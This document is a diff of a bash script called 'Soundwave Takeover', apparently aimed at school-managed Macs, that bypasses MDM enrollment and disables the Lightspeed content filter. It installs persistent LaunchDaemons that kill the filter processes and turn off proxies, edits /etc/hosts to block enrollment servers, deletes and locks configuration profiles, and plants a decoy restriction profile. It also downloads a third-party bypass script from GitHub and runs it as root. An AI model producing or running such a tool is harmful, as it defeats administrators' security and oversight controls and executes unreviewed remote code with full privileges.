@@ -1,98 +1,295 @@
 #!/bin/bash
 
 # --- COLORS ---
-C_GREEN='\033[1;32m'
-C_CYAN='\033[1;36m'
-C_RED='\033[1;31m'
-C_RESET='\033[0m'
+C_RESET='\033[0m'; C_RED='\033[1;31m'; C_GREEN='\033[1;32m'; C_YELLOW='\033[1;33m'; C_BLUE='\033[1;34m'; C_PURPLE='\033[1;35m'; C_CYAN='\033[1;36m'; C_WHITE='\033[1;37m'
 
-# --- DETECT DATA VOLUME ---
+# --- UI HEADER ---
+clear
+printf "${C_CYAN}╔══════════════════════════════════════════════════╗${C_RESET}\n"
+printf "${C_CYAN}║${C_WHITE}           🚀 SOUNDWAVE TAKEOVER (v19)           ${C_CYAN}║${C_RESET}\n"
+printf "${C_CYAN}╚══════════════════════════════════════════════════╝${C_RESET}\n"
+printf "${C_GREEN} [1]${C_RESET} Stop and Exit\n"
+printf "${C_GREEN} [2]${C_RESET} Bypass MDM + Kill Lightspeed\n"
+printf "${C_GREEN} [3]${C_RESET} Bypass MDM + Kill Lightspeed + Remove iPhone Mirroring Block\n"
+printf "${C_PURPLE} [4]${C_RESET} Bypass MDM + Kill Lightspeed + Custom Profile Remover\n"
+printf "${C_RED} [5]${C_RESET} Erasure (Nuclear Option - removes all profiles)\n"
+printf "${C_CYAN} [6]${C_RESET} Install Toggleable Lightspeed Deactivation\n"
+printf "${C_CYAN}╚══════════════════════════════════════════════════╝${C_RESET}\n"
+
+read -p "$(printf "${C_WHITE} 👉 Select an option [1-6]: ${C_RESET}")" menu_choice
+
+[ "$menu_choice" == "1" ] && exit 0
+[[ ! "$menu_choice" =~ ^[2-6]$ ]] && { printf "${C_RED}❌ Invalid choice.${C_RESET}\n"; exit 1; }
+
+# --- ENVIRONMENT DETECTION ---
+printf "\n${C_BLUE}[*] Detecting Environment...${C_RESET}\n"
+for disk in $(diskutil list | grep "APFS Volume" | grep -v "Recovery" | awk '{print $NF}'); do 
+    diskutil mount "$disk" >/dev/null 2>&1
+done
+
 DATA_VOL=""
 for vol in "/Volumes/Data" "/Volumes/Macintosh HD - Data"; do
     if [ -d "$vol/private/var/root" ]; then DATA_VOL="$vol"; break; fi
 done
 
-if [ -z "$DATA_VOL" ] && [ -d "/System/Library/CoreServices" ]; then
-    DATA_VOL="/"
+if [ -z "$DATA_VOL" ]; then
+    printf "${C_RED}❌ Data volume not found.${C_RESET}\n"
+    exit 1
+fi
+mount -uw "$DATA_VOL" 2>/dev/null
+printf "${C_GREEN}✅ Data Volume: $DATA_VOL${C_RESET}\n"
+
+# --- AUTO-DETECTION LOGIC ---
+PROFILE_DIR="$DATA_VOL/private/var/db/ConfigurationProfiles/Store"
+MDM_FILE=""
+
+if [ -f "$PROFILE_DIR/MDM_ComputerPrefs.plist" ]; then
+    MDM_FILE="$PROFILE_DIR/MDM_ComputerPrefs.plist"
+else
+    MDM_FILE=$(find "$PROFILE_DIR" -name "*.plist" 2>/dev/null | head -n 1)
 fi
 
-# --- BUILT-IN IPHONE MIRRORING REMOVER (WORKING BLOCK) ---
-remove_iphone_mirroring() {
-    printf "\n${C_CYAN}[*] Unblocking iPhone Mirroring (ScreenContinuity defaults)...${C_RESET}\n"
+if [ -z "$MDM_FILE" ]; then
+    printf "${C_YELLOW}[*] Target areas empty. Scanning drive for MDM file...${C_RESET}\n"
+    MDM_FILE=$(find "$DATA_VOL" -name "MDM_ComputerPrefs.plist" 2>/dev/null | head -n 1)
+fi
 
-    # Run for active console user if available
-    CONSOLE_USER=$(stat -f%Su /dev/console 2>/dev/null)
-    if [ -n "$CONSOLE_USER" ] && [ "$CONSOLE_USER" != "root" ]; then
-        sudo -u "$CONSOLE_USER" defaults write com.apple.ScreenContinuity MacModel -string "MacBookPro18,3" 2>/dev/null
-        sudo -u "$CONSOLE_USER" defaults write com.apple.ScreenContinuity IsRegionLocked -bool false 2>/dev/null
-        sudo -u "$CONSOLE_USER" defaults write com.apple.ScreenContinuity AppleInternal -bool true 2>/dev/null
-        sudo -u "$CONSOLE_USER" killall ScreenContinuityAgent 2>/dev/null || true
+# =================================================================
+# OPTION 6: TOGGLEABLE DEACTIVATION (SOUNDWAVE APP)
+# =================================================================
+if [ "$menu_choice" == "6" ]; then
+    printf "\n${C_CYAN}[*] Installing Soundwave Takeover App...${C_RESET}\n"
+    
+    # Create the toggle script
+    mkdir -p "$DATA_VOL/usr/local/bin"
+    cat << 'EOF' > "$DATA_VOL/usr/local/bin/soundwave-toggle.sh"
+#!/bin/bash
+while true; do
+    /usr/bin/pkill -9 lsfilter 2>/dev/null
+    /usr/bin/pkill -9 mobilefilter 2>/dev/null
+    /usr/sbin/networksetup -setautoproxystate "Wi-Fi" off 2>/dev/null
+    /usr/sbin/networksetup -setwebproxystate "Wi-Fi" off 2>/dev/null
+    /usr/sbin/networksetup -setsecurewebproxystate "Wi-Fi" off 2>/dev/null
+    sleep 15
+done
+EOF
+    chmod +x "$DATA_VOL/usr/local/bin/soundwave-toggle.sh"
+
+    # Create the App Bundle
+    APP_DIR="$DATA_VOL/Applications/Soundwave Takeover.app/Contents"
+    mkdir -p "$APP_DIR/MacOS" "$APP_DIR/Library/LaunchAgents"
+
+    # App Info.plist
+    cat << 'EOF' > "$APP_DIR/Info.plist"
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
+<plist version="1.0">
+<dict>
+    <key>CFBundleExecutable</key><string>SoundwaveTakeover</string>
+    <key>CFBundleIdentifier</key><string>com.custom.soundwave</string>
+    <key>CFBundleName</key><string>Soundwave Takeover</string>
+    <key>CFBundlePackageType</key><string>APPL</string>
+</dict>
+</plist>
+EOF
+
+    # Dummy executable
+    echo '#!/bin/bash' > "$APP_DIR/MacOS/SoundwaveTakeover"
+    chmod +x "$APP_DIR/MacOS/SoundwaveTakeover"
+
+    # LaunchAgent
+    cat << 'EOF' > "$APP_DIR/Library/LaunchAgents/com.custom.soundwave.plist"
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
+<plist version="1.0">
+<dict>
+    <key>Label</key><string>com.custom.soundwave</string>
+    <key>ProgramArguments</key>
+    <array><string>/bin/bash</string><string>/usr/local/bin/soundwave-toggle.sh</string></array>
+    <key>RunAtLoad</key><true/>
+</dict>
+</plist>
+EOF
+
+    printf "${C_GREEN}✅ Soundwave Takeover Installed!${C_RESET}\n"
+    printf "\n${C_YELLOW}HOW TO USE:${C_RESET}\n"
+    printf "1. Reboot and log in.\n"
+    printf "2. Go to System Settings > General > Login Items & Extensions.\n"
+    printf "3. Under 'Allow in the Background', find 'Soundwave Takeover'.\n"
+    printf "4. Toggle it ON to kill Lightspeed. Toggle it OFF to let it run.\n"
+    exit 0
+fi
+
+# =================================================================
+# OPTIONS 2-5: FORTRESS & MDM LOGIC
+# =================================================================
+
+# Deploy Lightspeed Killer for Options 2, 3, 4
+if [ "$menu_choice" != "5" ]; then
+    cat << 'EOF' > "$DATA_VOL/private/var/root/kill-ls.sh"
+#!/bin/bash
+pkill -9 lsfilter 2>/dev/null
+pkill -9 mobilefilter 2>/dev/null
+networksetup -setautoproxystate "Wi-Fi" off 2>/dev/null
+networksetup -setwebproxystate "Wi-Fi" off 2>/dev/null
+networksetup -setsecurewebproxystate "Wi-Fi" off 2>/dev/null
+EOF
+    chmod +x "$DATA_VOL/private/var/root/kill-ls.sh"
+    
+    cat << 'EOF' > "$DATA_VOL/Library/LaunchDaemons/com.custom.killls.plist"
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
+<plist version="1.0"><dict>
+<key>Label</key><string>com.custom.killls</string>
+<key>ProgramArguments</key><array><string>/bin/bash</string><string>/private/var/root/kill-ls.sh</string></array>
+<key>RunAtLoad</key><true/><key>StartInterval</key><integer>30</integer>
+</dict></plist>
+EOF
+fi
+
+# Option 2: Block MDM Servers
+if [ "$menu_choice" == "2" ]; then
+    HOSTS="$DATA_VOL/private/etc/hosts"
+    if [ -f "$HOSTS" ]; then
+        grep -v "deviceenrollment.apple.com" "$HOSTS" > "$HOSTS.tmp" && mv "$HOSTS.tmp" "$HOSTS"
+        printf "0.0.0.0 deviceenrollment.apple.com\n0.0.0.0 mdmenrollment.apple.com\n0.0.0.0 iprofiles.apple.com\n0.0.0.0 relay.lsaccess.me\n" >> "$HOSTS"
+    fi
+    printf "${C_GREEN}✅ MDM Servers Blocked.${C_RESET}\n"
+
+# Option 3: iPhone Mirroring Fix
+elif [ "$menu_choice" == "3" ]; then
+    find "$DATA_VOL/Users" -name "com.apple.ScreenContinuity.plist" -exec rm -f {} + 2>/dev/null
+    rm -rf "$DATA_VOL/private/var/db/ManagedClient/"* 2>/dev/null
+    rm -rf "$DATA_VOL/Library/Managed Preferences/"* 2>/dev/null
+
+    IPHONE_FILE=$(find "$DATA_VOL" -iname "*14CE4B3F*" 2>/dev/null | head -n 1)
+    if [ -n "$IPHONE_FILE" ]; then
+        chflags nouchg "$IPHONE_FILE" 2>/dev/null
+        rm -rf "$IPHONE_FILE" 2>/dev/null
     fi
 
-    # Also run directly for current context
-    defaults write com.apple.ScreenContinuity MacModel -string "MacBookPro18,3" 2>/dev/null
-    defaults write com.apple.ScreenContinuity IsRegionLocked -bool false 2>/dev/null
-    defaults write com.apple.ScreenContinuity AppleInternal -bool true 2>/dev/null
-    killall ScreenContinuityAgent 2>/dev/null || true
+    if [ -n "$MDM_FILE" ]; then
+        chflags nouchg "$MDM_FILE" 2>/dev/null
+        plutil -convert xml1 "$MDM_FILE" 2>/dev/null
+        j=0; DEL=()
+        while /usr/libexec/PlistBuddy -c "Print :PayloadContent:$j" "$MDM_FILE" >/dev/null 2>&1; do
+            /usr/libexec/PlistBuddy -c "Print :PayloadContent:$j" "$MDM_FILE" 2>/dev/null | grep -qiE "iphone|mirror" && DEL+=($j)
+            ((j++))
+        done
+        if [ ${#DEL[@]} -gt 0 ]; then
+            for idx in $(for i in "${DEL[@]}"; do echo $i; done | sort -rn); do 
+                /usr/libexec/PlistBuddy -c "Delete :PayloadContent:$idx" "$MDM_FILE"
+            done
+        fi
+        plutil -convert binary1 "$MDM_FILE" 2>/dev/null
+        chflags uchg "$MDM_FILE" 2>/dev/null
+    fi
 
-    printf "${C_GREEN}✅ iPhone Mirroring unblocked.${C_RESET}\n\n"
-}
+    TRAP_DIR="$DATA_VOL/private/var/db/ConfigurationProfiles/Store"
+    mkdir -p "$TRAP_DIR"
+    TRAP_FILE="$TRAP_DIR/14CE4B3F-F58A-4BEA-93C9-0F5917F9D083.plist"
+    chflags nouchg "$TRAP_FILE" 2>/dev/null
+    echo '<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd"><plist version="1.0"><dict><key>PayloadIdentifier</key><string>com.mosyle.restrictions.14</string><key>PayloadUUID</key><string>14CE4B3F-F58A-4BEA-93C9-0F5917F9D083</string><key>PayloadType</key><string>Configuration</string><key>PayloadContent</key><array/></dict></plist>' > "$TRAP_FILE"
+    chflags uchg "$TRAP_FILE"
 
-# --- MAIN MENU ---
-while true; do
-    printf "${C_CYAN}"
-    echo "=========================================="
-    echo "           LIGHTSPEED TAKEOVER            "
-    echo "=========================================="
-    printf "${C_RESET}"
-    echo "1) Lightspeed Takeover / Block Switch"
-    echo "2) Create Admin Account"
-    echo "3) SSH / Remote Access"
-    echo "4) MCP / AI Integration"
-    echo "5) iPhone Mirroring Remover"
-    echo "6) Soundwave App (GitHub)"
-    echo "7) Exit"
-    echo ""
-    read -p "Select option [1-7]: " menu_choice
+    cat << 'EOF' > "$DATA_VOL/private/var/root/guard-iphone.sh"
+#!/bin/bash
+TRAP="/private/var/db/ConfigurationProfiles/Store/14CE4B3F-F58A-4BEA-93C9-0F5917F9D083.plist"
+if [ ! -f "$TRAP" ]; then
+    mkdir -p /private/var/db/ConfigurationProfiles/Store
+    echo '<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd"><plist version="1.0"><dict><key>PayloadIdentifier</key><string>com.mosyle.restrictions.14</string><key>PayloadUUID</key><string>14CE4B3F-F58A-4BEA-93C9-0F5917F9D083</string><key>PayloadType</key><string>Configuration</string><key>PayloadContent</key><array/></dict></plist>' > "$TRAP"
+    chflags uchg "$TRAP" 2>/dev/null
+fi
+EOF
+    chmod +x "$DATA_VOL/private/var/root/guard-iphone.sh"
 
-    case "$menu_choice" in
-        1)
-            printf "${C_CYAN}[*] Running Lightspeed Takeover...${C_RESET}\n"
-            # Existing option 1 logic here
-            ;;
-        2)
-            printf "${C_CYAN}[*] Running Admin Bypass...${C_RESET}\n"
-            # Existing option 2 logic here
-            ;;
-        3)
-            printf "${C_CYAN}[*] SSH / Remote Access...${C_RESET}\n"
-            # Existing option 3 logic here
-            ;;
-        4)
-            printf "${C_CYAN}[*] MCP / AI Integration...${C_RESET}\n"
-            # Existing option 4 logic here
-            ;;
-        5)
-            remove_iphone_mirroring
-            ;;
-        6)
-            printf "\n${C_CYAN}[*] Fetching Soundwave Builder from GitHub...${C_RESET}\n"
-            curl -sL https://raw.githubusercontent.com/gragado7766/lightspeed_takeover/main/soundwave_builder.sh -o /tmp/sw_build.sh
+    cat << 'EOF' > "$DATA_VOL/Library/LaunchDaemons/com.custom.guardiphone.plist"
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
+<plist version="1.0"><dict>
+<key>Label</key><string>com.custom.guardiphone</string>
+<key>ProgramArguments</key><array><string>/bin/bash</string><string>/private/var/root/guard-iphone.sh</string></array>
+<key>RunAtLoad</key><true/><key>StartInterval</key><integer>10</integer>
+</dict></plist>
+EOF
+    bash "$DATA_VOL/private/var/root/guard-iphone.sh"
+    printf "${C_GREEN}✅ iPhone Mirroring Block Removed & Locked.${C_RESET}\n"
 
-            if [ -s "/tmp/sw_build.sh" ]; then
-                chmod +x /tmp/sw_build.sh
-                printf "${C_GREEN}✅ Builder downloaded. Executing...${C_RESET}\n\n"
-                bash /tmp/sw_build.sh "$DATA_VOL"
-            else
-                printf "${C_RED}❌ Failed to download builder script.${C_RESET}\n"
+# Option 4: Custom Strip
+elif [ "$menu_choice" == "4" ]; then
+    if [ -z "$MDM_FILE" ]; then
+        printf "${C_RED}❌ Could not find any MDM profile to edit.${C_RESET}\n"
+    else
+        TEMP="$DATA_VOL/private/var/root/temp.plist"
+        plutil -convert xml1 -o "$TEMP" "$MDM_FILE" 2>/dev/null
+        chflags nouchg "$MDM_FILE" 2>/dev/null
+        
+        j=0
+        while /usr/libexec/PlistBuddy -c "Print :PayloadContent:$j" "$TEMP" >/dev/null 2>&1; do
+            p_name=$(/usr/libexec/PlistBuddy -c "Print :PayloadContent:$j:PayloadDisplayName" "$TEMP" 2>/dev/null)
+            [ -z "$p_name" ] && p_name=$(/usr/libexec/PlistBuddy -c "Print :PayloadContent:$j:PayloadIdentifier" "$TEMP" 2>/dev/null)
+            [ -z "$p_name" ] && p_name="Unknown Payload $((j+1))"
+            printf "${C_PURPLE}$((j+1))) $p_name${C_RESET}\n"
+            ((j++))
+        done
+        
+        if [ "$j" -gt 0 ]; then
+            read -p "$(printf "${C_YELLOW}👉 Enter numbers to delete (e.g., 1, 3-5): ${C_RESET}")" selection
+            if [ -n "$selection" ]; then
+                ZERO_BASED=()
+                IFS=',' read -ra ADDR <<< "$selection"
+                for part in "${ADDR[@]}"; do
+                    part=$(echo "$part" | xargs)
+                    [[ "$part" =~ ^[0-9]+$ ]] && ZERO_BASED+=($((part - 1)))
+                    [[ "$part" =~ ^([0-9]+)-([0-9]+)$ ]] && for (( r=${BASH_REMATCH[1]}; r<=${BASH_REMATCH[2]}; r++ )); do ZERO_BASED+=($((r - 1))); done
+                done
+                sorted=($(for i in "${ZERO_BASED[@]}"; do echo $i; done | sort -rn))
+                for idx in "${sorted[@]}"; do
+                    [ "$idx" -ge 0 ] && [ "$idx" -lt "$j" ] && /usr/libexec/PlistBuddy -c "Delete :PayloadContent:$idx" "$TEMP"
+                done
+                cp "$TEMP" "$MDM_FILE"
+                chflags uchg "$MDM_FILE" 2>/dev/null
+                printf "${C_GREEN}✅ Selected items removed.${C_RESET}\n"
             fi
-            ;;
-        7)
-            printf "${C_GREEN}Exiting.${C_RESET}\n"
-            exit 0
-            ;;
-        *)
-            printf "${C_RED}Invalid option.${C_RESET}\n"
-            ;;
-    esac
-done
+        fi
+        rm -f "$TEMP"
+    fi
+
+# Option 5: Nuclear Erasure
+elif [ "$menu_choice" == "5" ]; then
+    rm -rf "$DATA_VOL/private/var/db/ConfigurationProfiles/"
+    mkdir -p "$DATA_VOL/private/var/db/ConfigurationProfiles/Settings"
+    touch "$DATA_VOL/private/var/db/ConfigurationProfiles/Settings/.profilesAreInstalled"
+    printf "${C_GREEN}✅ ALL profiles erased.${C_RESET}\n"
+fi
+
+# --- FINAL STEP: ASSAFDORI BYPASS & MDM DAEMON KILLER ---
+if [ "$menu_choice" != "5" ]; then
+    cat << 'EOF' > "$DATA_VOL/private/var/root/disable-mdm.sh"
+#!/bin/bash
+launchctl unload /System/Library/LaunchDaemons/com.apple.mdmclient.daemon.plist 2>/dev/null
+launchctl unload /System/Library/LaunchAgents/com.apple.mdmclient.agent.plist 2>/dev/null
+EOF
+    chmod +x "$DATA_VOL/private/var/root/disable-mdm.sh"
+    
+    cat << 'EOF' > "$DATA_VOL/Library/LaunchDaemons/com.custom.disablemdm.plist"
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
+<plist version="1.0"><dict>
+<key>Label</key><string>com.custom.disablemdm</string>
+<key>ProgramArguments</key><array><string>/bin/bash</string><string>/private/var/root/disable-mdm.sh</string></array>
+<key>RunAtLoad</key><true/>
+</dict></plist>
+EOF
+
+    printf "\n${C_BLUE}[*] Launching MDM Bypass...${C_RESET}\n"
+    printf "${C_YELLOW}Press Enter on the prompts to use defaults (Apple / 1234).${C_RESET}\n\n"
+    sleep 2
+    curl -sL https://raw.githubusercontent.com/assafdori/bypass-mdm/main/bypass-mdm-v2.sh -o /tmp/b.sh
+    chmod +x /tmp/b.sh
+    /tmp/b.sh
+fi
+
+printf "\n${C_CYAN}╔══════════════════════════════════════════════════╗${C_RESET}\n"
+printf "${C_CYAN}║${C_GREEN}      🏆 SCRIPT COMPLETE. REBOOT YOUR MAC.       ${C_CYAN}║${C_RESET}\n"
+printf "${C_CYAN}╚══════════════════════════════════════════════════╝${C_RESET}\n"
